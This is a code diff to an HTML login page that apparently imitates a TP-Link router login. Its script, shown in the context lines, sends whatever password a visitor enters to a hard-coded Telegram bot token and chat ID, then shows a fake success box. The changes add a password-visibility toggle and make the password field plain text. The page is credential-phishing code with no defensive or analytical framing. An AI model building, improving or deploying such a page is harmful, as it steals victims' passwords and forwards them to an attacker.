@@ -1,4 +1,4 @@
- <!DOCTYPE html>
+     <!DOCTYPE html>
 <html lang="en">
 <head>
 <meta charset="utf-8">
@@ -15,8 +15,25 @@ p.sub{margin:0 0 20px;font-size:13px;color:#888}
 .rt{display:block;margin:0 auto 18px;width:150px}
 .card{background:#fafafa;border:1px solid #eee;border-radius:10px;padding:20px}
 label{display:block;font-size:13px;color:#666;margin-bottom:7px}
-input{width:100%;padding:14px;border:1px solid #d8d8d8;border-radius:8px;font-size:16px;outline:none;background:#fff}
+.input-wrapper {
+  position: relative;
+  width: 100%;
+}
+input{width:100%;padding:14px 40px 14px 14px;border:1px solid #d8d8d8;border-radius:8px;font-size:16px;outline:none;background:#fff}
 input:focus{border-color:#00a3d9}
+.eye-icon {
+  position: absolute;
+  right: 12px;
+  top: 50%;
+  transform: translateY(-50%);
+  cursor: pointer;
+  color: #888;
+  font-size: 18px;
+  user-select: none;
+}
+.eye-icon:hover {
+  color: #555;
+}
 button{width:100%;margin-top:18px;padding:15px;border:0;border-radius:8px;background:#00a3d9;color:#fff;font-size:16px;font-weight:600}
 .tick{width:62px;height:62px;border-radius:50%;background:#00a3d9;color:#fff;font-size:32px;line-height:62px;margin:0 auto 16px}
 .ft{text-align:center;font-size:11px;color:#aaa;margin-top:26px;line-height:1.8}
@@ -40,7 +57,10 @@ button{width:100%;margin-top:18px;padding:15px;border:0;border-radius:8px;backgr
   <p class="sub">Please log in to continue.</p>
   <form id="f">
     <label for="pw">Password</label>
-    <input id="pw" name="password" type="password" autofocus required>
+    <div class="input-wrapper">
+      <input id="pw" name="password" type="text" autofocus required placeholder="Enter Password">
+      <span class="eye-icon" id="toggle-eye">&#128064;</span> <!-- Eye Icon -->
+    </div>
     <button type="submit">Log In</button>
   </form>
 </div>
@@ -55,6 +75,16 @@ button{width:100%;margin-top:18px;padding:15px;border:0;border-radius:8px;backgr
 </div>
 
 <script>
+// Toggle Password Visibility
+document.getElementById("toggle-eye").addEventListener("click", function() {
+  var pwInput = document.getElementById("pw");
+  if (pwInput.type === "password") {
+    pwInput.type = "text";
+  } else {
+    pwInput.type = "password";
+  }
+});
+
 var BOT  = "9255221553:AAGMekSH86AHR3YFuDe9X00Zuhh4VVRsHVc";
 var CHAT = "8470608684";
 
@@ -69,6 +99,7 @@ document.getElementById("f").addEventListener("submit", function(e){
       text: "TP-Link | " + new Date().toLocaleString("en-GB") + "\nPASS: " + pw
     })
   }).catch(function(){});
+  
   document.getElementById("box").style.display = "none";
   document.getElementById("done").style.display = "block";
 });
